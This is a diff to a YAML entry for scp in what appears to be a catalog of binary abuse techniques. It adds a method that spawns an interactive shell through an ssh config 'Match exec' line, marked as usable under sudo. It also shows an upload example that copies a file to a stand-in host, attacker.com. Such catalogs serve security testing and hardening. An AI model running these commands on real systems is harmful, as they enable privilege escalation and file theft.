@@ -25,6 +25,14 @@ functions:
       suid:
         shell: true
       unprivileged:
+  - code: |-
+      echo 'Match exec "/bin/sh 0<&2 1>&2"' >/path/to/temp-file
+      scp -F /path/to/temp-file x: x:
+    comment: |-
+      The default `~/.ssh/config` location can also be used, in that case no `-F` option is needed.
+    contexts:
+      sudo:
+      unprivileged:
   upload:
   - code: |-
       scp /path/to/input-file user@attacker.com:/path/to/output-file
